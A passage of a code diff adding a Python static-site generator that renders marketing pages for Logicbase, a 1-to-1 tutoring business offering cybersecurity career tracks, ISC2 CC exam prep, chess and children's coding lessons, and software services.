+            <a class="btn btn-primary" href="downloads/LogicBase_1to1_Programme_and_Pricing_Guide.pdf" target="_blank" rel="noopener">Programme &amp; Pricing PDF</a>
+            <a class="btn btn-ghost" href="downloads/00_Roadmaps_Overview.pdf" target="_blank" rel="noopener">8-Track Branching PDF</a>
+            <a class="btn btn-orange" href="track-selector.html">Find Your Track Online &rarr;</a>
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <section class="section">
+      <div class="container">
+        <div class="section-header reveal">
+          <p class="eyebrow eyebrow-orange">Frequently Asked Questions</p>
+          <h2>Everything prospective learners &amp; parents ask</h2>
+        </div>
+
+        <div class="faq-list reveal">
+          <div class="faq-item">
+            <button type="button" class="faq-trigger" aria-expanded="false" aria-controls="faq-a1">
+              <span>Do I need prior coding or IT experience before starting?</span>
+              <span class="faq-icon" aria-hidden="true">+</span>
+            </button>
+            <div class="faq-panel" id="faq-a1" hidden>
+              No. Module M00 starts from hardware, binary/hex, file headers, and setting up your workstation together live on screen share. If you already hold IT or networking fundamentals, we verify what you know during your trial and let you skip redundant foundation modules.
+            </div>
+          </div>
+
+          <div class="faq-item">
+            <button type="button" class="faq-trigger" aria-expanded="false" aria-controls="faq-a2">
+              <span>Do I have to pay extra monthly fees for TryHackMe, Hack The Box, or cloud sandboxes?</span>
+              <span class="faq-icon" aria-hidden="true">+</span>
+            </button>
+            <div class="faq-panel" id="faq-a2" hidden>
+              Never. Every lab runs 100% locally and for free on your laptop using Kali Linux (WSL2/VM), Wireshark, Cisco Packet Tracer, OpenSSL, Python, and Logicbase's custom offline packet captures, logs, SQLite databases, and Mini-SIEM.
+            </div>
+          </div>
+
+          <div class="faq-item">
+            <button type="button" class="faq-trigger" aria-expanded="false" aria-controls="faq-a3">
+              <span>What laptop specifications are recommended?</span>
+              <span class="faq-icon" aria-hidden="true">+</span>
+            </button>
+            <div class="faq-panel" id="faq-a3" hidden>
+              Any 64-bit Windows 10/11, macOS, or Linux laptop with Core i5 / Ryzen 5 (or Apple Silicon), <strong>8 GB+ RAM</strong> (16 GB comfortable), and ~80 GB free SSD space. For the 45-minute trial lesson, zero downloads or installs are needed—it runs straight in your browser.
+            </div>
+          </div>
+
+          <div class="faq-item">
+            <button type="button" class="faq-trigger" aria-expanded="false" aria-controls="faq-a4">
+              <span>Do you offer group classes, or is everything strictly 1-to-1?</span>
+              <span class="faq-icon" aria-hidden="true">+</span>
+            </button>
+            <div class="faq-panel" id="faq-a4" hidden>
+              Everything is strictly 1-to-1 over live webcam and two-way screen share. That lets us slow down on tricky lab steps, debug your actual setup live, and tailor pacing around work, school, or exam deadlines.
+            </div>
+          </div>
+        </div>
+      </div>
+    </section>"""
+    return _render_page(
+        slug="cybersecurity.html",
+        title="1-to-1 Cybersecurity Academy | Labs, 7 Tracks & Capstones | Logicbase",
+        description="Inspect all 23 modules and 114 offline labs across Logicbase's 1-to-1 Cybersecurity coaching programme: DFIR, SOC, Network Security, Pentesting, AppSec, Cloud & GRC.",
+        body_html=body,
+        schemas=schemas,
+    )
+
+
+# ---------------------------------------------------------------------------
+# 3. DEDICATED ISC2 CC PAGE (isc2-cc.html)
+# ---------------------------------------------------------------------------
+def page_isc2_cc() -> str:
+    schemas = [
+        {
+            "@context": "https://schema.org",
+            "@type": "Course",
+            "name": "Logicbase 1-to-1 ISC2 Certified in Cybersecurity (CC) Exam Prep Path",
+            "description": "Cherry-picked 23-session hands-on lab path mapped 100% to all five official ISC2 CC exam domains (+7 optional networking pre-sprint sessions).",
+            "provider": {"@type": "Organization", "name": "Logicbase Software & Educational Services", "url": f"{BASE_URL}/"},
+            "courseMode": "online",
+        },
+        _breadcrumb("ISC2 CC Exam Prep", "isc2-cc.html"),
+    ]
+    body = """    <section class="page-hero">
+      <div class="container">
+        <nav class="breadcrumb" aria-label="Breadcrumb">
+          <a href="index.html">Home</a> <span aria-hidden="true">/</span>
+          <a href="courses.html">1-to-1 Courses</a> <span aria-hidden="true">/</span>
+          <span>ISC2 CC Exam Prep</span>
+        </nav>
+        <span class="status-badge available">Cherry-Picked Certification Track &middot; 100% 5-Domain Coverage</span>
+        <h1>ISC2 Certified in Cybersecurity (CC) — Through Live Labs</h1>
+        <p class="lede">Stop memorising flashcards you forget a week later. Follow a targeted <strong>23-session 1-to-1 path</strong> cherry-picked from our practitioner curriculum to hit every single official ISC2 CC domain hands-on—taught by an ISC2 CC certified engineer.</p>
+        <div class="cta">
+          <a class="btn btn-orange" href="contact.html?topic=isc2">Book 45-Min Trial &amp; Baseline Check</a>
+          <a class="btn btn-primary" href="downloads/09_ISC2_CC_Exam_Prep_Path.pdf" target="_blank" rel="noopener">Download 23-Session Syllabus PDF</a>
+        </div>
+      </div>
+    </section>
+
+    <section class="section">
+      <div class="container split">
+        <div class="reveal">
+          <p class="eyebrow">Official Blueprint Coverage</p>
+          <h2>Every exam weight covered with practical proof.</h2>
+          <p>Why do many beginners stall on ISC2 CC scenario questions? Because reading definitions like <em>RBAC</em>, <em>DMZ</em>, <em>X.509</em>, or <em>RPO/RTO</em> isn't the same as configuring ACLs, inspecting certificates in OpenSSL, and calculating recovery windows yourself.</p>
+          <div class="stats" style="margin-top:20px;">
+            <div>
+              <p class="stat">23 Sessions</p>
+              <p class="small">Direct Exam Path (34.5 live hrs &middot; ~12 wks @ 2/wk)</p>
+            </div>
+            <div>
+              <p class="stat">+7 Optional</p>
+              <p class="small">Zero-Tech Networking Pre-Sprint if starting from scratch</p>
+            </div>
+          </div>
+        </div>
+
+        <div class="domain-bars reveal" aria-label="ISC2 CC Exam Domain Weights">
+          <h3 style="margin:0 0 4px;">Official 5-Domain Exam Weights (100%)</h3>
+          <div class="domain-row">
+            <div class="domain-row-head"><span>Domain 1: Security Principles, Governance &amp; Risk</span><span>26% (6 Labs)</span></div>
+            <div class="domain-track"><div class="domain-fill" style="width:26%; background:#0f172a;"></div></div>
+          </div>
+          <div class="domain-row">
+            <div class="domain-row-head"><span>Domain 4: Network Security &amp; Defence</span><span>24% (5 Labs)</span></div>
+            <div class="domain-track"><div class="domain-fill" style="width:24%; background:#0284c7;"></div></div>
+          </div>
+          <div class="domain-row">
+            <div class="domain-row-head"><span>Domain 3: Access Controls Concepts</span><span>22% (2 Labs)</span></div>
+            <div class="domain-track"><div class="domain-fill" style="width:22%; background:#6c5ce7;"></div></div>
+          </div>
+          <div class="domain-row">
+            <div class="domain-row-head"><span>Domain 5: Security Operations &amp; Cryptography</span><span>18% (8 Labs)</span></div>
+            <div class="domain-track"><div class="domain-fill" style="width:18%; background:#e84c22;"></div></div>
+          </div>
+          <div class="domain-row">
+            <div class="domain-row-head"><span>Domain 2: BC/DR &amp; Incident Response</span><span>10% (2 Labs)</span></div>
+            <div class="domain-track"><div class="domain-fill" style="width:10%; background:#059669;"></div></div>
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <section class="section alt">
+      <div class="container">
+        <div class="section-header reveal">
+          <p class="eyebrow">Exact Session Mapping</p>
+          <h2>The 23 Cherry-Picked Sessions (+7 Optional Pre-Sprint)</h2>
+          <p class="lede">Every completed session earns full credit if you later continue into any Logicbase Career Specialisation.</p>
+        </div>
+
+        <div class="table-wrap reveal">
+          <table class="data-table">
+            <thead>
+              <tr><th>Stage &amp; Domain</th><th>Weight</th><th>Sessions Included</th><th>What You Actually Do Live</th></tr>
+            </thead>
+            <tbody>
+              <tr><td><strong>Optional Stage 0</strong><br>Zero-Tech Pre-Sprint</td><td>Prep</td><td><code>M00-S01</code> + <code>M02-S01..S06</code> (7 sess.)</td><td>Laptop setup, OSI/TCP-IP, ARP, IPv4 subnetting, TCP/UDP ports, DNS &amp; DHCP in Wireshark/Packet Tracer <em>(skip if you already know networking basics)</em>.</td></tr>
+              <tr><td><strong>Stage 1 &middot; Domain 1</strong><br>Security Principles</td><td>26%</td><td><code>M04-S01..S04</code> + <code>M20-S01..S02</code> (6 sess.)</td><td>CIA/DAD, AAA &amp; Non-Repudiation, Defence-in-Depth, Control Categories, Ethics &amp; Cyber Law, Policies/Standards &amp; Quantitative/Qualitative Risk.</td></tr>
+              <tr><td><strong>Stage 2 &middot; Domain 3</strong><br>Access Controls</td><td>22%</td><td><code>M09-S01</code>, <code>M09-S03</code> (2 sess.)</td><td>Know/Have/Are MFA factors, TOTP visualiser, physical/logical controls, DAC/MAC/RBAC/ABAC, PAM/JIT, JML &amp; Zero Trust access reviews.</td></tr>
+              <tr><td><strong>Stage 3 &middot; Domain 4</strong><br>Network Security</td><td>24%</td><td><code>M10-S01..S05</code> (5 sess.)</td><td>VLAN 802.1Q segmentation, DMZ design, Stateless ACLs vs Stateful NGFWs, VPNs (WireGuard/IPsec), Suricata IDS/IPS &amp; WPA2/WPA3 switch hardening.</td></tr>
+              <tr><td><strong>Stage 4 &middot; Domain 5</strong><br>SecOps &amp; Crypto</td><td>18%</td><td><code>M08-S01..S04</code>, <code>M11-S01..S02</code>, <code>M12-S03</code>, <code>M13-S01</code> (8 sess.)</td><td>Hashing vs AES vs RSA/ECC, Digital Signatures, X.509 PKI &amp; TLS 1.3, Malware &amp; SPF/DKIM/DMARC phishing triage, CIS hardening, NTP &amp; centralised logs.</td></tr>
+              <tr><td><strong>Stage 5 &middot; Domain 2</strong><br>BC, DR &amp; Incident Resp.</td><td>10%</td><td><code>M14-S01</code>, <code>M14-S03</code> (2 sess.)</td><td>SANS PICERL / NIST 800-61 containment drills, BCP vs DRP, RPO/RTO maths &amp; 3-2-1-1-0 backup verification drills.</td></tr>
+            </tbody>
+          </table>
+        </div>
+
+        <div class="education-cta reveal">
+          <h4>Exam-Day Blueprint + Next Step</h4>
+          <p>Official exam format: <strong>100 multiple-choice questions &middot; 2 hours &middot; linear navigation (no going back) &middot; 700/1000 passing score</strong>. Download the complete printable path or book your 45-minute trial to check whether you need the 23-session or 30-session start.</p>
+          <div class="cta" style="justify-content:center;">
+            <a class="btn btn-primary" href="downloads/09_ISC2_CC_Exam_Prep_Path.pdf" target="_blank" rel="noopener">Download ISC2 CC PDF Syllabus</a>
+            <a class="btn btn-orange" href="contact.html?topic=isc2">Book 45-Min Trial Session</a>
+          </div>
+        </div>
+      </div>
+    </section>"""
+    return _render_page(
+        slug="isc2-cc.html",
+        title="ISC2 CC Exam Prep Path (23 Live Labs) | Logicbase 1-to-1",
+        description="Pass ISC2 Certified in Cybersecurity (CC) through 23 hands-on 1-to-1 sessions mapped 100% to all 5 official exam domains. Zero flashcards cramming.",
+        body_html=body,
+        schemas=schemas,
+    )
+
+
+# ---------------------------------------------------------------------------
+# 4. SCALABLE COURSE CATALOGUE (courses.html)
+# ---------------------------------------------------------------------------
+def page_courses() -> str:
+    schemas = [
+        {
+            "@context": "https://schema.org",
+            "@type": "ItemList",
+            "name": "Logicbase 1-to-1 Course Catalogue",
+            "itemListElement": [
+                {"@type": "ListItem", "position": 1, "name": "Cybersecurity, Networking & Linux Coaching", "url": f"{BASE_URL}/cybersecurity.html"},
+                {"@type": "ListItem", "position": 2, "name": "ISC2 CC Exam Prep Path (23 Sessions)", "url": f"{BASE_URL}/isc2-cc.html"},
+                {"@type": "ListItem", "position": 3, "name": "Chess, Board Games & Strategic Coaching", "url": f"{BASE_URL}/chess-and-strategy.html"},
+                {"@type": "ListItem", "position": 4, "name": "Software Engineering, Python & JavaScript (Coming Soon)", "url": f"{BASE_URL}/contact.html?topic=upcoming"},
+            ],
+        },
+        _breadcrumb("1-to-1 Courses", "courses.html"),
+    ]
+    body = """    <section class="page-hero">
+      <div class="container">
+        <nav class="breadcrumb" aria-label="Breadcrumb">
+          <a href="index.html">Home</a> <span aria-hidden="true">/</span> <span>1-to-1 Course Catalogue</span>
+        </nav>
+        <span class="status-badge available">100% Strictly 1-to-1 &middot; Lab-First Catalogue</span>
+        <h1>All 1-to-1 Courses &amp; Coaching Pathways</h1>
+        <p class="lede">Every Logicbase course runs strictly 1-to-1 over live webcam and screen share—no group crowds. Filter our active offerings and upcoming engineering tracks below.</p>
+      </div>
+    </section>
+
+    <section class="section">
+      <div class="container">
+        <div class="filter-pills" id="catalogue-filters" role="group" aria-label="Filter courses by category">
+          <button type="button" class="filter-btn" data-filter="all" aria-pressed="true">All Offerings (7)</button>
+          <button type="button" class="filter-btn" data-filter="available" aria-pressed="false">Available Now (4)</button>
+          <button type="button" class="filter-btn" data-filter="cyber" aria-pressed="false">Cybersecurity (2)</button>
+          <button type="button" class="filter-btn" data-filter="strategy" aria-pressed="false">Chess &amp; Strategy (2)</button>
+          <button type="button" class="filter-btn" data-filter="upcoming" aria-pressed="false">Coming Soon (3)</button>
+        </div>
+        <p id="catalog-count" class="small" aria-live="polite" style="margin-bottom:20px; font-weight:600;">Showing 7 of 7 1-to-1 offerings</p>
+
+        <div class="track-grid">
+          <article class="track-card catalog-card" data-tags="available cyber">
+            <span class="status-badge available">Available Now &middot; 1-to-1</span>
+            <h3>Cybersecurity Career Tracks (7 Branches)</h3>
+            <p>72–81 structured lab sessions from zero tech to mid-level readiness in DFIR, SOC, Network Security, Pentesting, AppSec, Cloud, or GRC.</p>
+            <ul class="feature-benefits">
+              <li>100% free local labs &amp; offline student packs</li>
+              <li>Ends with live Capstone + CV/Interview sprint</li>
+            </ul>
+            <p style="margin-top:16px;"><a class="link" href="cybersecurity.html">Explore full 114-session curriculum &rarr;</a></p>
+          </article>
+
+          <article class="track-card catalog-card" data-tags="available cyber">
+            <span class="status-badge available">Available Now &middot; 1-to-1</span>
+            <h3>ISC2 CC Exam Prep Path (23 Sessions)</h3>
+            <p>Cherry-picked practical lab sprint mapped 100% to all 5 official ISC2 Certified in Cybersecurity domains (+7 optional networking sessions).</p>
+            <ul class="feature-benefits">
+              <li>Full credit toward any career track later</li>
+              <li>Interactive offline quizzes &amp; domain checks</li>
+            </ul>
+            <p style="margin-top:16px;"><a class="link" href="isc2-cc.html">Inspect 23-session path &rarr;</a></p>
+          </article>
+
+          <article class="track-card catalog-card" data-tags="available strategy">
+            <span class="status-badge available">Available Now &middot; 1-to-1</span>
+            <h3>Chess &amp; Scrabble Strategy Coaching</h3>
+            <p>Personalised 1-to-1 openings, middlegame tactics, endgames, Scrabble strategy, and analytical calculation taught since 2015.</p>
+            <ul class="feature-benefits">
+              <li>Beginners to tournament preparation</li>
+              <li>Online webcam or local arrangement</li>
+            </ul>
+            <p style="margin-top:16px;"><a class="link" href="chess-and-strategy.html">Explore strategy coaching &rarr;</a></p>
+          </article>
+
+          <article class="track-card catalog-card" data-tags="available strategy">
+            <span class="status-badge available">Available Now &middot; Ages 6+</span>
+            <h3>Children's Digital Literacy &amp; Beginner Coding</h3>
+            <p>Typing accuracy, safe computer skills, visual problem-solving logic, and first Python programs tailored gently to each child's pace.</p>
+            <ul class="feature-benefits">
+              <li>Clear progress notes shared with parents</li>
+              <li>Hands-on mini projects every lesson</li>
+            </ul>
+            <p style="margin-top:16px;"><a class="link" href="chess-and-strategy.html#kids">See young learner curriculum &rarr;</a></p>
+          </article>
+
+          <article class="track-card catalog-card upcoming-card" data-tags="upcoming">
+            <span class="status-badge coming-soon">Coming Soon &middot; 1-to-1</span>
+            <h3>Software Engineering &amp; Backend Architecture</h3>
+            <p>Structured 1-to-1 mastery of REST/API engineering, PostgreSQL data modelling, Git workflows, testing, and cloud deployment habits.</p>
+            <ul class="feature-benefits">
+              <li>Same lab-first &amp; offline workbook model</li>
+              <li>Targeted 1-to-1 help available now on request</li>
+            </ul>
+            <p style="margin-top:16px;"><a class="link" href="contact.html?topic=upcoming">Join early interest list &rarr;</a></p>
+          </article>
+
+          <article class="track-card catalog-card upcoming-card" data-tags="upcoming">
+            <span class="status-badge coming-soon">Coming Soon &middot; 1-to-1</span>
+            <h3>Python Programming — Practical Mastery</h3>
+            <p>From zero coding background to clean automation scripts, file/API pipelines, data structures, and maintainable problem solving.</p>
+            <ul class="feature-benefits">
+              <li>Live pair-programming on screen share</li>
+              <li>Hands-on scripts you keep and run locally</li>
+            </ul>
+            <p style="margin-top:16px;"><a class="link" href="contact.html?topic=upcoming">Join early interest list &rarr;</a></p>
+          </article>
+
+          <article class="track-card catalog-card upcoming-card" data-tags="upcoming">
+            <span class="status-badge coming-soon">Coming Soon &middot; 1-to-1</span>
+            <h3>JavaScript &amp; Modern Web Engineering</h3>
+            <p>Semantic HTML, modern responsive CSS, core JavaScript, DOM events, async APIs, and accessible frontend fundamentals without shortcuts.</p>
+            <ul class="feature-benefits">
+              <li>Understand how browsers &amp; state truly work</li>
+              <li>Real UI builds &amp; browser debugging drills</li>
+            </ul>
+            <p style="margin-top:16px;"><a class="link" href="contact.html?topic=upcoming">Join early interest list &rarr;</a></p>
+          </article>
+        </div>
+      </div>
+    </section>"""
+    return _render_page(
+        slug="courses.html",
+        title="1-to-1 Courses Catalogue | Cybersecurity, Chess & Coding | Logicbase",
+        description="Browse all active and upcoming strictly 1-to-1 lab-first courses at Logicbase: Cybersecurity career tracks, ISC2 CC, Chess & Strategy, Python, JavaScript & SWE.",
+        body_html=body,
+        schemas=schemas,
+    )
+
+
+# ---------------------------------------------------------------------------
+# 5. CHESS, STRATEGY & KIDS (chess-and-strategy.html)
+# ---------------------------------------------------------------------------
+def page_chess() -> str:
+    schemas = [
+        {
+            "@context": "https://schema.org",
+            "@type": "Course",
+            "name": "Logicbase 1-to-1 Chess, Scrabble & Strategic Foundations",
+            "description": "Private 1-to-1 chess coaching, Scrabble strategy, board-game critical thinking, and children's digital & coding foundations since 2015.",
+            "provider": {"@type": "Organization", "name": "Logicbase Software & Educational Services", "url": f"{BASE_URL}/"},
+        },
+        _breadcrumb("Chess & Strategy", "chess-and-strategy.html"),
+    ]
+    body = """    <section class="page-hero">
+      <div class="container">
+        <nav class="breadcrumb" aria-label="Breadcrumb">
+          <a href="index.html">Home</a> <span aria-hidden="true">/</span>
+          <a href="courses.html">1-to-1 Courses</a> <span aria-hidden="true">/</span>
+          <span>Chess &amp; Strategy</span>
+        </nav>
+        <span class="status-badge available">Teaching 1-to-1 Since 2015 &middot; Ages 6+ &amp; Adults</span>
+        <h1>Chess, Board Games &amp; Strategic Thinking</h1>
+        <p class="lede">Before building software or defending networks, clear multi-step calculation starts with how you think. One-on-one coaching in Chess, Scrabble, Logic Puzzles, and Young Learner Digital Foundations.</p>
+        <div class="cta">
+          <a class="btn btn-orange" href="contact.html?topic=chess">Book a 1-to-1 Chess or Strategy Call</a>
+        </div>
+      </div>
+    </section>
+
+    <section class="section boardgames-section">
+      <div class="container">
+        <div class="section-header reveal">
+          <p class="eyebrow eyebrow-orange">Strategic Board Games</p>
+          <h2>Pattern Recognition, Calculation &amp; Calm Under Pressure</h2>
+        </div>
+
+        <div class="track-grid reveal">
+          <div class="boardgame-card">
+            <div class="game-icon">♟️</div>
+            <h3>Chess Mastery (1-to-1)</h3>
+            <p>Build sound opening principles, tactical vision, strategic middlegame plans, and confident endgame technique at your own rating level.</p>
+            <ul class="game-benefits">
+              <li>Opening fundamentals &amp; piece coordination</li>
+              <li>Tactical motifs (forks, pins, skewers, discovered checks)</li>
+              <li>Practical endgame conversion &amp; game review</li>
+              <li>School &amp; amateur tournament preparation</li>
+            </ul>
+          </div>
+
+          <div class="boardgame-card">
+            <div class="game-icon">🎴</div>
+            <h3>Scrabble &amp; Strategy Games</h3>
+            <p>Sharpen vocabulary, rack management, board geometry, risk-reward evaluation, and quick mental calculation through Scrabble and classic strategy games.</p>
+            <ul class="game-benefits">
+              <li>High-value word patterns &amp; vowel-consonant balance</li>
+              <li>Defensive board control &amp; timing</li>
+              <li>Deductive reasoning &amp; logic puzzles</li>
+              <li>Confidence in competitive timed play</li>
+            </ul>
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <section id="kids" class="section alt">
+      <div class="container">
+        <div class="section-header reveal">
+          <p class="eyebrow">Young Learners (Ages 6+)</p>
+          <h2>Digital Foundations &amp; Beginner Coding for Children</h2>
+          <p class="lede">Gentle 1-to-1 guidance with visible parent feedback so progress stays clear, pressure-free, and encouraging.</p>
+        </div>
+
+        <div class="track-grid reveal">
+          <div class="track-card">
+            <div class="game-icon">💻</div>
+            <h3>Computer Skills &amp; Digital Safety</h3>
+            <p>Build fluent everyday computer confidence—files, folders, touch typing, safe web research, and responsible digital habits.</p>
+            <ul class="feature-benefits">
+              <li>Operating systems &amp; clean file organisation</li>
+              <li>Touch typing speed &amp; accuracy</li>
+              <li>Practical online safety &amp; critical thinking</li>
+            </ul>
+          </div>
+
+          <div class="track-card">
+            <div class="game-icon">🐍</div>
+            <h3>Visual Logic to Python Fundamentals</h3>
+            <p>Turn screen time into creation time—start with visual block logic and graduate smoothly to writing real Python mini-projects together.</p>
+            <ul class="feature-benefits">
+              <li>Loops, variables &amp; step-by-step problem breakdown</li>
+              <li>Mini games &amp; interactive exercises</li>
+              <li>Regular summary updates shared with parents</li>
+            </ul>
+          </div>
+        </div>
+
+        <div class="education-cta reveal">
+          <h4>Interested in 1-to-1 Chess or Young Learner Lessons?</h4>
+          <p>Sessions run online globally over webcam (or locally by arrangement) with flexible weekly scheduling.</p>
+          <a class="btn btn-accent" href="contact.html?topic=chess">Schedule an Intro Lesson &rarr;</a>
+        </div>
+      </div>
+    </section>"""
+    return _render_page(
+        slug="chess-and-strategy.html",
+        title="1-to-1 Chess, Board Games & Kids Coaching | Logicbase",
+        description="Private 1-to-1 Chess mastery, Scrabble strategy, logical reasoning, and digital/Python coding foundations for ages 6+ taught since 2015.",
+        body_html=body,
+        schemas=schemas,
+    )
+
+
+# ---------------------------------------------------------------------------
+# 6. SOFTWARE STUDIO (software.html)
+# ---------------------------------------------------------------------------
+def page_software() -> str:
+    schemas = [
+        {
+            "@context": "https://schema.org",
+            "@type": "Service",
+            "serviceType": "Custom Software Engineering, APIs, Cloud & EdTech Development",
+            "provider": {"@type": "Organization", "name": "Logicbase Software & Educational Services", "url": f"{BASE_URL}/"},
+            "areaServed": "Worldwide",
+        },
+        _breadcrumb("Software Studio", "software.html"),
+    ]
+    body = """    <section class="page-hero">
+      <div class="container">
+        <nav class="breadcrumb" aria-label="Breadcrumb">
+          <a href="index.html">Home</a> <span aria-hidden="true">/</span> <span>Software Studio</span>
+        </nav>
+        <span class="status-badge available">Software Engineering Studio &middot; Remote Worldwide</span>
+        <h1>Dependable Web Systems, APIs &amp; EdTech Builds</h1>
+        <p class="lede">The same engineering rigour behind Logicbase's technical labs goes into every client build: clean architecture, security-first defaults, automated testing, and reliable cloud delivery.</p>
+        <div class="cta">
+          <a class="btn btn-primary" href="contact.html?topic=software">Discuss Your Project</a>
+        </div>
+      </div>
+    </section>
+
+    <section class="section software-section">
+      <div class="container">
+        <div class="track-grid reveal">
+          <div class="track-card">
+            <div class="game-icon">🧱</div>
+            <h3>Web &amp; Backend Engineering</h3>
+            <p>Maintainable backend services and responsive web applications engineered for clarity and uptime.</p>
+            <ul class="feature-benefits">
+              <li>API-first architecture &amp; clean contracts</li>
+              <li>Relational databases (PostgreSQL / SQLite)</li>
+              <li>Performance profiling &amp; observability</li>
+            </ul>
+          </div>
+
+          <div class="track-card">
+            <div class="game-icon">🔗</div>
+            <h3>APIs, Automation &amp; Integrations</h3>
+            <p>Connect your existing business systems cleanly with automated workflows, webhooks, and custom internal tooling.</p>
+            <ul class="feature-benefits">
+              <li>REST / JSON API design &amp; authentication</li>
+              <li>Third-party payment &amp; SaaS integrations</li>
+              <li>Reliable error handling &amp; backwards compatibility</li>
+            </ul>
+          </div>
+
+          <div class="track-card">
+            <div class="game-icon">☁️</div>
+            <h3>Secure Cloud &amp; DevOps</h3>
+            <p>Harden infrastructure, CI/CD pipelines, and access controls so deployments stay repeatable and secure.</p>
+            <ul class="feature-benefits">
+              <li>IAM least-privilege &amp; secret hygiene</li>
+              <li>Containerisation (Docker) &amp; CI automation</li>
+              <li>Threat modelling &amp; baseline hardening</li>
+            </ul>
+          </div>
+
+          <div class="track-card">
+            <div class="game-icon">📚</div>
+            <h3>Custom EdTech &amp; Lab Workbenches</h3>
+            <p>Purpose-built learning platforms, offline-capable HTML assessment engines, and automated curriculum tooling.</p>
+            <ul class="feature-benefits">
+              <li>Tamper-evident offline quizzes &amp; gradebooks</li>
+              <li>Curriculum generators &amp; interactive sandboxes</li>
+              <li>Accessible multi-device UI design</li>
+            </ul>
+          </div>
+        </div>
+
+        <div class="track-cta reveal" style="text-align:center; padding:36px; border-radius:16px; border:2px solid var(--primary);">
+          <h3>Need an engineer who builds with security in mind?</h3>
+          <p class="lede">Share your scope, timeline, or technical bottleneck—I work directly with founders and teams across timezones.</p>
+          <a class="btn btn-primary" href="contact.html?topic=software">Request a Project Discovery Call</a>
+        </div>
+      </div>
+    </section>"""
+    return _render_page(
+        slug="software.html",
+        title="Software Engineering Studio | Web, APIs, Cloud & EdTech | Logicbase",
+        description="Custom backend systems, API integrations, secure cloud DevOps, and interactive EdTech assessment platforms built by Logicbase.",
+        body_html=body,
+        schemas=schemas,
+    )
+
+
+# ---------------------------------------------------------------------------
+# 7. TRACK SELECTOR (track-selector.html)
+# ---------------------------------------------------------------------------
+def page_track_selector() -> str:
+    schemas = [
+        {
+            "@context": "https://schema.org",
+            "@type": "WebApplication",
+            "name": "Logicbase Cybersecurity Career Track Matcher",
+            "applicationCategory": "EducationalApplication",
+            "operatingSystem": "Any Browser",
+            "url": f"{BASE_URL}/track-selector.html",
+        },
+        _breadcrumb("Track Matcher", "track-selector.html"),
+    ]
+    body = """    <section class="page-hero">
+      <div class="container selector-container">
+        <nav class="breadcrumb" aria-label="Breadcrumb">
+          <a href="index.html">Home</a> <span aria-hidden="true">/</span>
+          <a href="cybersecurity.html">Cybersecurity Academy</a> <span aria-hidden="true">/</span>
+          <span>Track Matcher</span>
+        </nav>
+        <span class="status-badge available">Interactive 2-Minute Diagnostic</span>
+        <h1>Find Your Ideal Cybersecurity Career Path</h1>
+        <p class="lede">Answer 12 plain-English scenario questions below—no technical experience required. See which of our 7 specialisations matches how you naturally think, then book a 45-minute live trial.</p>
+      </div>
+    </section>
+
+    <section class="section">
+      <div class="container selector-container">
+        <div class="selector-progress no-print">
+          <div>
+            <strong>Progress:</strong> <span id="answeredLabel">0 / 12 Questions Answered</span>
+          </div>
+          <div style="display:flex; gap:10px; flex-wrap:wrap;">
+            <a class="btn btn-ghost" href="downloads/00_Roadmaps_Overview.pdf" target="_blank" rel="noopener">All 8 Tracks PDF</a>
+            <button type="button" class="btn btn-ghost" onclick="resetTrackSelector()">Reset Answers</button>
+          </div>
+        </div>
+
+        <form id="track-selector-form" class="no-print" novalidate>
+          <div class="selector-q">
+            <div class="selector-profile-grid">
+              <div>
+                <label for="matcher-goal" style="display:block; font-weight:700; font-size:13.5px; margin-bottom:6px;">Your Current Starting Goal</label>
+                <select id="matcher-goal" name="goal" style="width:100%; padding:10px 12px; border-radius:10px; border:1px solid var(--border); background:var(--bg); color:var(--text); font:inherit;">
+                  <option value="Complete Beginner / Career Switch">Complete Beginner / Career Switch</option>
+                  <option value="ISC2 CC Exam Prep + Career">ISC2 CC Exam Prep &amp; Career Path</option>
+                  <option value="University Student">University Student Building Career Direction</option>
+                </select>
+              </div>
+              <div>
+                <label for="matcher-pace" style="display:block; font-weight:700; font-size:13.5px; margin-bottom:6px;">Preferred Weekly Live Pace</label>
+                <select id="matcher-pace" name="pace" style="width:100%; padding:10px 12px; border-radius:10px; border:1px solid var(--border); background:var(--bg); color:var(--text); font:inherit;">
+                  <option value="2">2 &times; 90-min sessions/week (Recommended)</option>
+                  <option value="1">1 &times; 90-min session/week (Steady Budget Pace)</option>
+                  <option value="3">3 &times; 90-min sessions/week (Accelerated)</option>
+                </select>
+              </div>
+            </div>
+            <p class="small" style="color:var(--muted); margin:6px 0 0;">All 7 specialisations share the exact same 59-session Core, so your path stays flexible until Session 59.</p>
+          </div>
+
+          <div id="questionsContainer"></div>
+
+          <div style="display:flex; gap:14px; align-items:center; flex-wrap:wrap; margin-top:20px;">
+            <button type="submit" class="btn btn-primary">Reveal My Compatible Track &rarr;</button>
+            <span id="selectorError" role="alert" style="color:#ef4444; font-weight:600; font-size:14px;"></span>
+          </div>
+        </form>
+
+        <div id="resultCard" class="selector-result" aria-live="polite">
+          <div style="display:flex; flex-wrap:wrap; justify-content:space-between; align-items:center; gap:10px;">
+            <h2 style="margin:0;">Your Logicbase Track Compatibility Result</h2>
+            <span class="status-badge available" id="resultGoalBadge">1-to-1 Lab-First Roadmap</span>
+          </div>
+
+          <div class="match-banner" id="matchBanner">
+            <span class="match-pill" id="matchPill">TOP MATCH</span>
+            <h3 style="margin:0 0 6px; font-size:22px; color:#ffffff;" id="matchTitle">Recommended Track</h3>
+            <p style="margin:0; font-size:14.5px; color:rgba(255,255,255,0.95);" id="matchWhy"></p>
+          </div>
+
+          <div class="result-metrics">
+            <div class="metric-box"><strong>Total Sessions &amp; Live Hours</strong><span id="metricSessions">—</span></div>
+            <div class="metric-box"><strong>Estimated Timeline</strong><span id="metricDuration">—</span></div>
+            <div class="metric-box"><strong>Final Capstone Mission</strong><span id="metricCapstone">—</span></div>
+            <div class="metric-box"><strong>Starting Step</strong><span id="metricStart">45-Min Hands-On Trial Session</span></div>
+          </div>
+
+          <h3 style="margin:0 0 10px; font-size:16px;">Compatibility Across All 7 Specialisations</h3>
+          <div id="compatBars"></div>
+          <p class="small" id="runnerUpNote" style="color:var(--muted); margin-top:10px;"></p>
+
+          <div style="display:flex; flex-wrap:wrap; gap:10px; margin-top:20px;" class="no-print">
+            <a id="bookMatchBtn" class="btn btn-orange" href="contact.html?topic=cyber">Book 45-Min Trial for This Track &rarr;</a>
+            <a id="whatsappBookBtn" class="btn btn-accent" href="https://wa.me/+2347069032691" target="_blank" rel="noreferrer">WhatsApp Trial Inquiry</a>
